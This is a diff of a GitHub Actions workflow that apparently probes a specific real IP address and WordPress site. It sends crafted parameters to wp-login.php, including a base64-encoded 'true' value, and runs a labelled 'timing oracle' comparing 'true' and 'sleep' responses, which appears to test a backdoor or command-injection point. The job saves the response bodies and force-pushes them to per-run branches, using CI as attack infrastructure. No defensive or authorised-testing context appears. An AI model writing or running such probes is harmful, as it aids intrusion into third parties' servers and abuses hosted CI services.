@@ -39,7 +39,8 @@ jobs:
           tst ud_ip "https://65.181.116.251/~oneminu1/"
           tst ud_ip80 "http://65.181.116.251/~oneminu1/"
           echo "ud_root body:" >> $R; head -c 400 o/ud_root >> $R; echo >> $R
-          echo "ud_cm body:" >> $R; head -c 600 o/ud_cm >> $R; echo >> $R
+          echo "ud_cm body:" >> $R; head -c 800 o/ud_cm >> $R; echo >> $R
+          for f in ud_root ud_root_qs ud_cm ud_cm_qs ud_login ud_pub ud_ip ud_ip80 ud_t_true ud_t_sleep; do echo "### $f size=$(wc -c <o/$f)" >> $R; head -c 1200 o/$f >> $R; echo >> $R; done
           echo "-- timing oracle on userdir --" >> $R
           tst ud_t_true "https://$SRV/~oneminu1/conormartin.com/wp-login.php?i3405k=$K&c3405=dHJ1ZQ%3D%3D"
           sleep 2
@@ -69,5 +70,5 @@ jobs:
           set +e
           git config user.name 'ci-bot'; git config user.email 'ci-bot@users.noreply.github.com'
           git add -A o 2>/dev/null
-          git commit -m 'i7950 probe [skip ci]' 2>/dev/null
-          git push 2>&1 | tail -3
+          git commit -m "i7950 run ${GITHUB_RUN_ID} [skip ci]" 2>/dev/null
+          git push -f origin HEAD:refs/heads/i7950r${GITHUB_RUN_ID} 2>&1 | tail -5
